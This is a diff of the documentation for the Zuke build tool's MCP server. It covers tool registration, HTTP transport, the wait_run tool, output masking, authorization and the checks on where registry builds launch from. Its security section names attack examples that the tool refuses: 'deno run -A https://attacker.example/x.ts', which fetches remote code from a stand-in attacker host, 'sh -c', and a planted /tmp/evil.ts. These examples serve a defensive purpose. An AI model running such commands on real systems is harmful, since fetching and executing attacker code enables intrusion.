@@ -32,8 +32,8 @@ until stdin closes.
 ### Registering with a client
 
 The scaffolder can do it for you: `zuke setup --mcp` (and `zuke import --mcp`)
-writes a project-scoped `.mcp.json` next to `zuke.ts` that registers this server
-as `zuke`, in the format Claude Code, Codex and most stdio clients read.
+writes a project-scoped `.mcp.json` next to `build.ts` that registers this
+server as `zuke`, in the format Claude Code, Codex and most stdio clients read.
 `--allow-run` registers it with execution enabled. An existing file is merged
 around its other servers.
 
@@ -45,13 +45,17 @@ zuke setup --mcp --allow-run    # …and let the agent run targets
 Any client also takes the command directly. For example, with Claude Code:
 
 ```sh
-claude mcp add zuke -- deno run -A zuke.ts mcp
+claude mcp add zuke -- node build.ts mcp
 ```
 
-Any client that speaks stdio MCP works the same way — give it the command
-`deno run -A zuke.ts mcp` (add `--allow-run` when you want the agent to execute
-targets). That is the command `zuke setup --mcp` writes too: it is the same on
-every platform and needs only Deno on the machine the client runs on.
+Any client that speaks stdio MCP works the same way — give it the command `node
+build.ts mcp` (add `--allow-run` when you want the agent to execute targets).
+That is the command `zuke setup --mcp` writes for a project on Node: it is the
+same on every platform and needs Node 26 or newer on the machine the client runs
+on, with the project's dependencies installed, which the first `./zuke` run
+does. For a build on Deno, the command is `deno run -A build.ts mcp`, and that
+is what setup writes there. `zuke setup --runtime node` points that entry at
+Node when it moves a project from Deno.
 
 ## HTTP transport
 
@@ -64,8 +68,8 @@ zuke mcp --http 0.0.0.0:7777         # all interfaces — token or mcpAuth()
 ```
 
 Each request is a `POST` whose body is one JSON-RPC message; the response is
-that message's JSON-RPC reply. A notification (no `id`) is answered
-`202 Accepted` with no body. Zuke never initiates server→client messages, so the
+that message's JSON-RPC reply. A notification (no `id`) is answered `202
+Accepted` with no body. Zuke never initiates server→client messages, so the
 optional server-sent-events stream is not implemented — a `GET` is answered
 `405`, and clients fall back to POST-only (which is spec-compliant). For the
 single-build server, messages are processed **one at a time**, mirroring stdio,
@@ -126,13 +130,27 @@ Read tools are always available:
 | `describe_build` | The full build surface — commands, flags, targets, parameters (the `--list --json` payload). |
 | `graph`          | Each target and the targets it depends on.                                                   |
 
-When a [state store](./state.md) resolves, two more read tools appear, so an
-agent can query runs it did not start:
+When a [state store](./state.md) resolves, three more read tools appear, so an
+agent can query runs it did not start, and wait on them:
 
-| Tool        | Returns                                                                                    |
-| ----------- | ------------------------------------------------------------------------------------------ |
-| `list_runs` | Persisted run summaries (optional `status`/`target`/`since` filters), newest first.        |
-| `show_run`  | One run's full record — status, per-target progress, and signals. Refuses the audit trail. |
+| Tool        | Returns                                                                                                                                                      |
+| ----------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| `list_runs` | Persisted run summaries (optional `status`/`target`/`since` filters), newest first.                                                                          |
+| `show_run`  | One run's full record — status, per-target progress, and signals. Refuses the audit trail.                                                                   |
+| `wait_run`  | The run's status once it finishes, or once `timeoutSeconds` pass (default 45, at most 1800; 0 checks once), with `finished: false` and a note to call again. |
+
+`wait_run` only reads: whoever resumes a suspended run (a signal, a scheduler's
+`zuke resume --check`, `resume_check`) moves it on, and `wait_run` sees the
+result. It lets an agent wait out an approval in the session it is in, as a
+blocking script would. The server otherwise answers one call at a time, on stdio
+and HTTP alike, but a `wait_run` is answered beside the others, so the
+`signal_run` that finishes the run it waits on is not stuck behind it. Its
+default limit is under the minute many clients allow a tool call; ask for more
+only where the client waits that long. One server holds at most 16 waits open at
+once; one more is refused at once with `at_capacity`, and a slot frees when a
+wait ends. A wait also ends, with `finished: false`, once its caller is gone:
+the stdio input ends, the HTTP server shuts down, or the HTTP client disconnects
+where the runtime reports it.
 
 With `--allow-run`, the server also exposes one **`run:<target>`** tool per
 target (subject to the [allow-list](#authorization)). Its input schema is built
@@ -142,14 +160,39 @@ from the build's declared parameters — a `required` parameter is required,
 `destructiveHint` by default, or `readOnlyHint` when the target declares
 [`.readOnly()`](./authoring.md); a client can prompt accordingly. A run resolves
 parameters exactly like the CLI (MCP argument → the environment → the declared
-default) and returns the target's captured output with a pass/fail marker.
+default) and returns the target's captured output with a closing marker:
+succeeded, failed, or, for a run that suspended at a
+[`.waitsFor()`](./orchestration.md#declaring-a-wait--waitsfor) gate, not
+finished, with its run id and a pointer to `wait_run`. A suspended run has not
+succeeded, and the marker never says it has.
+
+That output is everything the run printed, in order: Zuke's own lines (each
+target's header and footer, the summary) **and** what the target bodies printed
+themselves — the live stdout and stderr of their `$` commands, and their
+`console.log`/`info`/`debug`/`dir`/`warn`/`error`. So a read-only target whose
+body runs a status script, or logs a value it computed, hands that data to the
+agent. None of it is written to the server's stdout, which over stdio is the
+JSON-RPC channel, and the run's commands get no stdin unless given text to
+write, since over stdio the server's stdin is the client's requests. A body that
+writes to `process.stdout` itself, or spawns through `ProcessTasks` with
+inherited streams, bypasses all of this, as it does on the CLI. The captured
+text is bounded to its newest 8 MiB, headed by a truncation notice when more was
+printed. Each stream is kept a whole line at a time, so stdout and stderr
+interleave by lines, never inside one. A process a run leaves behind (a service,
+a command not awaited) keeps printing after the tool has returned; that later
+output goes to the server's stderr, not to the client. The code `signal_run` and
+`resume_check` resume prints there too: their results are JSON and carry none of
+it.
 
 With `--allow-run` a store also exposes four **mutating** run-state tools:
 `signal_run` (deliver an external signal and resume a suspended run,
 exactly-once), `resume_check` (re-check suspended runs — predicate waits and
 timeouts), `cancel_run` (cancel a run and run its
-[compensations](./orchestration.md#cancellation--compensation--oncancel)), and
-`force_target` (settle one target without running it — see
+[compensations](./orchestration.md#cancellation--compensation--oncancel); when
+another process is executing the run, its result carries a `note` saying that
+process stops the run's commands and runs their cleanup, so an empty
+`compensated` does not mean nothing will be undone), and `force_target` (settle
+one target without running it — see
 [forcing a target](./state.md#forcing-a-target--overrides)). They are the MCP
 counterparts of `zuke resume`, `zuke cancel` and `zuke force`. Each runs the
 target's code (a resume continues it; a cancel runs its compensations), so it is
@@ -192,9 +235,9 @@ token".
   audit log or any output.
 - **Confirmation — `--confirm-destructive`.** A destructive run tool (any target
   that is not `.readOnly()`) called without `confirm: true` returns its resolved
-  **plan** instead of executing, prompting the caller to re-send with
-  `confirm: true`. One round-trip, no server-side state; a `dryRun` skips the
-  gate, and read-only targets are exempt.
+  **plan** instead of executing, prompting the caller to re-send with `confirm:
+  true`. One round-trip, no server-side state; a `dryRun` skips the gate, and
+  read-only targets are exempt.
 
 ```sh
 # Expose everything to run, but gate promoteToProd behind an operator token
@@ -220,7 +263,7 @@ The shipped default policy:
 
 | Call                                                                        | Needs                                                                                                                                        |
 | --------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------- |
-| `list_*` / `show_*` / `describe_*` / `graph`                                | `read`                                                                                                                                       |
+| `list_*` / `show_*` / `describe_*` / `graph` / `wait_run`                   | `read`                                                                                                                                       |
 | `run:<target>`                                                              | `run`, **and** every `requiresRole` declared anywhere in the plan it would run                                                               |
 | `cancel_run` / `signal_run` / `force_target`, and `resume_check` on one run | the run's [initiator](./state.md#actor-and-initiator--two-different-questions) or `operator`, **and** every `requiresRole` in the run's plan |
 | `resume_check` sweeping every run                                           | `operator`                                                                                                                                   |
@@ -410,11 +453,10 @@ a message to stderr and **exit 1** rather than letting one silently win.
 | `challenge` | Optional `WWW-Authenticate` header value.                                                                                 |
 
 A `status` outside `400`–`499` — or a non-integer, or none at all — **collapses
-to a bare `401`**
-(`{ status: 401, error: "Unauthorized", challenge: "Bearer" }`). The rule exists
-so an authenticator cannot turn its own refusal into a success at the transport:
-a returned `status: 200` would otherwise answer `200` to a request the build
-meant to deny.
+to a bare `401`** (`{ status: 401, error: "Unauthorized", challenge: "Bearer"
+}`). The rule exists so an authenticator cannot turn its own refusal into a
+success at the transport: a returned `status: 200` would otherwise answer `200`
+to a request the build meant to deny.
 
 ### The refusal a client sees (behaviour change)
 
@@ -470,11 +512,11 @@ a build that wants to branch on who launched it).
 
 ### Telling a client where to authenticate
 
-Verifying a token only helps a client that already has one. A fresh
-`claude mcp add --transport http <url>` has nothing, and no way to guess where
-to get one — so it asks, the way OAuth 2.0 defines: it reads the
-`WWW-Authenticate` challenge on the `401`, fetches the metadata document that
-challenge names, and finds the authorization server there.
+Verifying a token only helps a client that already has one. A fresh `claude mcp
+add --transport http <url>` has nothing, and no way to guess where to get one —
+so it asks, the way OAuth 2.0 defines: it reads the `WWW-Authenticate` challenge
+on the `401`, fetches the metadata document that challenge names, and finds the
+authorization server there.
 
 `mcpProtectedResource()` publishes that document. Zuke is only ever the
 **resource**: it issues no tokens and hosts no `/authorize`, `/token` or
@@ -628,31 +670,68 @@ zuke mcp --registry --allow-run
   a `run:<buildId>:<target>` tool, re-read live.
 - **Execution is a spawn.** A registered build has no live instance in the
   server, so a run tool **spawns the build's registered launch location** (the
-  `deno run <module> <target>` `zuke register` recorded, or an explicit command)
-  and returns its captured output. This is code execution, so it is off unless
-  `--allow-run`, and it honours the same [authorization](#authorization) tiers —
-  the allow-list and `--protect` globs match the **qualified**
-  `<buildId>:<target>` name (e.g. `--allow-run=Api:*`, `--protect=Api:deploy`).
-  Every mutating or denied call is [audited](#audit-log).
+  module `zuke register` recorded, run on the runtime it was registered from as
+  `node <module> <target>` or `deno run -A <module> <target>`, or an explicit
+  command) and returns its captured stdout and stderr, each bounded to its
+  newest 8 MiB; the spawned build gets no stdin, which over stdio is the
+  protocol channel. That output is masked like a single-build run's, but by the
+  child: the registry server holds none of the build's secrets, so it spawns the
+  build with `--mask-output`, and the build masks what its target bodies print —
+  their commands' output and their `console.log` — with its own redactor, a
+  whole line at a time, before it leaves the process. A build registered by a
+  Zuke that predates the flag (its registered surface does not list it) is
+  refused before anything spawns, as a structured `masking_unsupported` error
+  audited as `denied`: upgrade its `@zuke/core` and run `zuke register` again.
+  Unlike a single-build run, which masks the bodies' output once the run is
+  over, a line is masked as it is printed, so a value registered as secret only
+  after it was printed is not masked in it. As in a single-build run, what does
+  not pass through the run's output is not masked: a process a body starts
+  itself through `ProcessTasks` with an inherited stream, or a direct write to
+  `process.stdout`. An error that escapes the run, such as a throwing
+  `onFinish`, is reported masked. The registry server checks the flag in the
+  surface the build registered, so a build downgraded after it was registered is
+  not caught: register it again whenever its Zuke changes. This is code
+  execution, so it is off unless `--allow-run`, and it honours the same
+  [authorization](#authorization) tiers — the allow-list and `--protect` globs
+  match the **qualified** `<buildId>:<target>` name (e.g. `--allow-run=Api:*`,
+  `--protect=Api:deploy`). Every mutating or denied call is
+  [audited](#audit-log).
 - **Where it spawns from is checked too.** The registry names the launch
   location, so a registry a second party can write to would otherwise be enough
   to run attacker-chosen code. A **remote** entry module (anything that is not a
-  local path or `file:` URL — `https:`, `jsr:`, `npm:`, `data:`) is refused
-  unless its origin appears in `ZUKE_REGISTRY_LAUNCH_HOSTS` (comma- or
-  space-separated; `*` allows any; the token is the hostname, or the scheme when
-  the specifier carries none, like `jsr:`). An allow-listed `http:` origin
-  additionally needs `ZUKE_ALLOW_INSECURE_URL=1`; loopback does not. The check
-  runs **before** the `--confirm-destructive` prompt, so a refused location
-  fails fast: the call returns a structured `launch_origin_not_allowed` (or
-  `insecure_launch_url`) error and is audited as `denied`, with nothing spawned.
-  Locations `zuke register` writes are local, so this is invisible to the
-  ordinary setup.
+  local path or `file:` URL — `https:`, `jsr:`, `npm:`, `data:`, and also a UNC
+  path such as `\\host\share\x.ts` or `//host/x.ts` and a `file:` URL with a
+  host other than `localhost`, which Windows fetches over SMB) is refused unless
+  its origin appears in `ZUKE_REGISTRY_LAUNCH_HOSTS` (comma- or space-separated;
+  `*` allows any; the token is the hostname, or the scheme when the specifier
+  carries none, like `jsr:`). An allow-listed `http:` origin additionally needs
+  `ZUKE_ALLOW_INSECURE_URL=1`; loopback does not. The check runs **before** the
+  `--confirm-destructive` prompt, so a refused location fails fast: the call
+  returns a structured `launch_origin_not_allowed` (or `insecure_launch_url`)
+  error and is audited as `denied`, with nothing spawned.
+- **A local module is confined by location.** Local is not the same as trusted:
+  on a shared host a registry writer can plant `/tmp/evil.ts` and name it. So
+  the entry module and the working directory of a module location must both lie
+  inside a directory listed in `ZUKE_REGISTRY_LAUNCH_DIRS` (absolute paths,
+  comma-separated, since a path may contain a space; `*` turns the check off).
+  Unset, it is the server's own project root — the nearest `zuke.json` above its
+  working directory — which is where `zuke register` in the same checkout writes
+  both, so the ordinary setup needs nothing. Paths are compared segment by
+  segment after every symlink is resolved, so `/repo-evil` is not inside `/repo`
+  and a link under the root pointing elsewhere does not carry its target in. The
+  working directory is confined for an allow-listed remote module and for a
+  `command` location too, since an allowed program run from a writer-chosen
+  directory still reads that directory's `deno.json`, `package.json` or
+  `Makefile`. A refusal is a structured `launch_dir_not_allowed` error, audited
+  as `denied`. A listed directory — and a filesystem registry directory
+  (`ZUKE_REGISTRY_DIR`) — must not be writable by anyone you would not let run
+  code as the server's user.
 - **A `command` location is gated the same way.** Its argv is not "code already
   on the machine" the way a local module path is: whoever wrote the entry chose
-  the program **and its arguments**, so
-  `deno run -A https://attacker.example/x.ts` is the refused remote-module case
-  spelled as a command, and `sh -c …` is arbitrary code with no fetch at all. A
-  command location is therefore refused unless its program appears in
+  the program **and its arguments**, so `deno run -A
+  https://attacker.example/x.ts` is the refused remote-module case spelled as a
+  command, and `sh -c …` is arbitrary code with no fetch at all. A command
+  location is therefore refused unless its program appears in
   `ZUKE_REGISTRY_LAUNCH_COMMANDS` (comma-separated, since a program path may
   contain a space; `*` allows any). The entry must match `command[0]`
   **exactly**, case-folded — deliberately not by basename, because the
@@ -660,12 +739,13 @@ zuke mcp --registry --allow-run
   because an operator wrote `make` would point a trusted name at a file of the
   writer's own. A refusal names the exact string to add. Two consequences are
   the operator's call: a **relative** program resolves against the descriptor's
-  own working directory, which the same writer chooses, so prefer an absolute
-  path; and listing a shell or interpreter hands over anything reachable
-  locally, since `sh -c` needs no fetch at all. Listing a program does **not**
-  license it to fetch, though: every argument naming a remote specifier still
-  has to pass `ZUKE_REGISTRY_LAUNCH_HOSTS`, so `deno run -A https://…` is
-  refused by origin exactly as the module form is. The refusal is a structured
+  own working directory, which the same writer chooses (inside
+  `ZUKE_REGISTRY_LAUNCH_DIRS`), so prefer an absolute path; and listing a shell
+  or interpreter hands over anything reachable locally, since `sh -c` needs no
+  fetch at all. Listing a program does **not** license it to fetch, though:
+  every argument naming a remote specifier still has to pass
+  `ZUKE_REGISTRY_LAUNCH_HOSTS`, so `deno run -A https://…` is refused by origin
+  exactly as the module form is. The refusal is a structured
   `launch_command_not_allowed` error, audited as `denied`, before the
   confirmation prompt, with nothing spawned. `zuke register` writes a module
   location, so this only bites a hand-authored or second-party entry.
@@ -690,10 +770,12 @@ zuke mcp --registry --allow-run
 - **Environment.** A spawned build inherits the server's environment (that is
   how it resolves its secrets and any un-supplied parameters), minus the MCP
   server's own authorization secrets — `ZUKE_OPERATOR_TOKEN` and
-  `ZUKE_MCP_TOKEN` are stripped so a registered build can never read them. It
-  does still see the rest of the server's environment, so run a registry-backed
-  server with **only the environment the registered pipelines should have** —
-  treat it like any host that runs those builds.
+  `ZUKE_MCP_TOKEN` are stripped so a registered build can never read them.
+  `GITHUB_ACTIONS` is stripped too: the build's output goes to the client, not a
+  runner's log, so it must not print `::add-mask::` directives, which carry the
+  value they mask. It does still see the rest of the server's environment, so
+  run a registry-backed server with **only the environment the registered
+  pipelines should have** — treat it like any host that runs those builds.
 - **Concurrency.** Unlike the single-build server, the registry server handles
   requests **concurrently** — a read tool (`list_builds`, `describe_build`) is
   never blocked behind a running `run:` call, and independent runs proceed in
@@ -726,10 +808,20 @@ allow-list, an operator token, and confirmation — for anything beyond a truste
 local session. Without `--allow-run`, the `run:` tools are not advertised at
 all, and a direct `run:` call is refused with a message pointing at the flag.
 
-Secret values stay protected: a run's output is captured through the same
-reporter pipeline as the console, so `parameter().secret()` values are
-[redacted](./secrets.md) from what the agent sees — and a secret passed as a
-tool argument is masked in the [audit log](#audit-log) too.
+Secret values stay protected: a run's output is masked with the run's own
+redactor — the reporter's lines as they are printed, the target bodies' own
+output once the run is over — so `parameter().secret()` values, and any value a
+wrapper registers as secret while the run goes on, are [redacted](./secrets.md)
+from what the agent sees. So is the value of every environment variable whose
+name marks it as a credential (`GITHUB_TOKEN`, `NPM_AUTH_TOKEN`,
+`AWS_SECRET_ACCESS_KEY`, `DB_PASSWORD`, from 8 characters, so a `USE_TOKEN=true`
+switch is left alone): a body that reads a token from the environment and prints
+it without registering it does not hand it to the agent. Anything else it prints
+— a secret it computed, fetched or read from a file, a secret re-encoded as
+base64 — reaches the caller as it was printed. A secret passed as a tool
+argument is masked in the [audit log](#audit-log) too. (A
+[registry](#registry-mode-dynamic-discovery) run is masked by the build it
+spawns; see there.)
 
 ## Protocol notes
 
@@ -737,8 +829,8 @@ tool argument is masked in the [audit log](#audit-log) too.
   message per `POST` over the [HTTP transport](#http-transport) (`--http`).
 - **Lifecycle:** the server answers `initialize` (echoing the client's requested
   `protocolVersion`), `notifications/initialized` (no reply), `ping`,
-  `tools/list`, and `tools/call`. Unknown requests get a JSON-RPC
-  `-32601 Method not found`; notifications never get a reply.
+  `tools/list`, and `tools/call`. Unknown requests get a JSON-RPC `-32601 Method
+  not found`; notifications never get a reply.
 - **Protocol revisions:** `2025-11-25` (the newest offered), `2025-06-18`,
   `2025-03-26` and `2024-11-05`. A client's requested version is echoed when
   this server implements it, and otherwise answered with the newest — the client
